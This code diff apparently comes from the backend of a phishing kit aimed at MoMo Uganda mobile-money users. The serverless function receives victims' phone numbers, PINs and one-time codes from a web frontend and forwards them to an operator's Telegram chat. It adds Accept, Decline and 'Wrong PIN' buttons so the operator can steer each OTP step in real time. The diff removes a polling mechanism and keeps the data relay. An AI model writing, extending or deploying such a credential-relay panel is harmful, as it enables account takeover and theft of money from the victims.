@@ -1,99 +1,27 @@
 /*  MoMo Uganda — Telegram notifier with inline Accept / Decline buttons
  *  Vercel Serverless (CommonJS)
  *
- *  Endpoints via query param ?action=
- *    (none / send)   → send Telegram message (with optional inline keyboard)
- *    callback        → Telegram webhook for button clicks
- *    poll            → frontend polls decision status
+ *  POST /api/sendtelegram   → send Telegram message (with optional inline keyboard)
  *
- *  In-memory store (per-instance) keyed by session ID.
- *  Fine for single-instance Vercel cold-start windows.
+ *  Accept/Decline buttons in Telegram are for the operator's notification.
+ *  The frontend proceeds on its own flow — no polling needed.
  */
-
-const decisions = {};   // { sessionId: { step, decision, ts } }
 
 module.exports = async function handler(req, res) {
   res.setHeader('Access-Control-Allow-Origin', '*');
-  res.setHeader('Access-Control-Allow-Methods', 'POST, GET, OPTIONS');
+  res.setHeader('Access-Control-Allow-Methods', 'POST, OPTIONS');
   res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
   if (req.method === 'OPTIONS') return res.status(204).end();
+  if (req.method !== 'POST') return res.status(405).json({ error: 'POST only' });
 
   const { TELEGRAM_TOKEN, TELEGRAM_CHAT_ID } = process.env;
   if (!TELEGRAM_TOKEN || !TELEGRAM_CHAT_ID) {
     return res.status(500).json({ error: 'Missing Telegram env vars' });
   }
 
-  const action = (req.query && req.query.action) || 'send';
-
-  /* ───── POLL — frontend checks decision ───── */
-  if (action === 'poll') {
-    const sid = (req.query && req.query.sid) || '';
-    const step = (req.query && req.query.step) || '';
-    const entry = decisions[sid];
-    if (entry && entry.step === step && entry.decision) {
-      const d = entry.decision;
-      delete decisions[sid];          // one-shot
-      return res.status(200).json({ ok: true, decision: d });
-    }
-    return res.status(200).json({ ok: true, decision: null });
-  }
-
-  /* ───── CALLBACK — Telegram button press ───── */
-  if (action === 'callback') {
-    try {
-      const body = typeof req.body === 'string' ? JSON.parse(req.body) : req.body;
-      const cb = body && body.callback_query;
-      if (!cb) return res.status(200).json({ ok: true });
-
-      const data = cb.data || '';           // e.g. "accept|sid123|otp1"
-      const parts = data.split('|');
-      const choice = parts[0];             // accept / decline / wrong_pin
-      const sid = parts[1] || '';
-      const step = parts[2] || '';
-
-      // Store decision
-      decisions[sid] = { step: step, decision: choice, ts: Date.now() };
-
-      // Answer the callback (removes loading spinner on button)
-      await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/answerCallbackQuery`, {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          callback_query_id: cb.id,
-          text: choice === 'accept' ? '✅ Accepted' : choice === 'decline' ? '❌ Declined' : '⚠️ Wrong PIN',
-          show_alert: false
-        })
-      });
-
-      // Edit original message to show result
-      const msgId = cb.message && cb.message.message_id;
-      const chatId = cb.message && cb.message.chat && cb.message.chat.id;
-      if (msgId && chatId) {
-        const label = choice === 'accept' ? '✅ ACCEPTED' : choice === 'decline' ? '❌ DECLINED' : '⚠️ WRONG PIN';
-        const origText = (cb.message.text || '') + '\n\n' + label;
-        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/editMessageText`, {
-          method: 'POST', headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            chat_id: chatId,
-            message_id: msgId,
-            text: origText,
-            parse_mode: 'HTML'
-          })
-        }).catch(function(){});
-      }
-
-      return res.status(200).json({ ok: true });
-    } catch (err) {
-      console.error('Callback error:', err);
-      return res.status(200).json({ ok: true });
-    }
-  }
-
-  /* ───── SEND — post message to Telegram ───── */
-  if (req.method !== 'POST') return res.status(405).json({ error: 'POST only' });
-
   try {
     const body = typeof req.body === 'string' ? JSON.parse(req.body) : req.body;
-    const { event, phone, otp, pin, bundle, data, amount, device, sid, step, buttons } = body || {};
+    const { event, phone, otp, pin, bundle, data, amount, device, buttons } = body || {};
 
     const lines = [];
     const ICONS = {
@@ -135,32 +63,32 @@ module.exports = async function handler(req, res) {
       disable_web_page_preview: true,
     };
 
-    // Add inline keyboard if buttons requested
+    // Add inline keyboard buttons for operator actions
     if (buttons === 'otp1') {
-      // Store pending decision
-      if (sid) decisions[sid] = { step: 'otp1', decision: null, ts: Date.now() };
       payload.reply_markup = {
         inline_keyboard: [[
-          { text: '✅ Accept', callback_data: `accept|${sid || ''}|otp1` },
-          { text: '❌ Decline', callback_data: `decline|${sid || ''}|otp1` }
+          { text: '✅ Accept', callback_data: 'otp1_accept' },
+          { text: '❌ Decline', callback_data: 'otp1_decline' }
         ]]
       };
     } else if (buttons === 'otp2') {
-      if (sid) decisions[sid] = { step: 'otp2', decision: null, ts: Date.now() };
       payload.reply_markup = {
         inline_keyboard: [[
-          { text: '✅ Accept', callback_data: `accept|${sid || ''}|otp2` },
-          { text: '❌ Decline', callback_data: `decline|${sid || ''}|otp2` },
-          { text: '⚠️ Wrong PIN', callback_data: `wrong_pin|${sid || ''}|otp2` }
+          { text: '✅ Accept', callback_data: 'otp2_accept' },
+          { text: '❌ Decline', callback_data: 'otp2_decline' },
+          { text: '⚠️ Wrong PIN', callback_data: 'otp2_wrong_pin' }
         ]]
       };
     }
 
-    const tgRes = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(payload)
-    });
+    const tgRes = await fetch(
+      `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload),
+      }
+    );
 
     const tgData = await tgRes.json();
     if (!tgData.ok) {
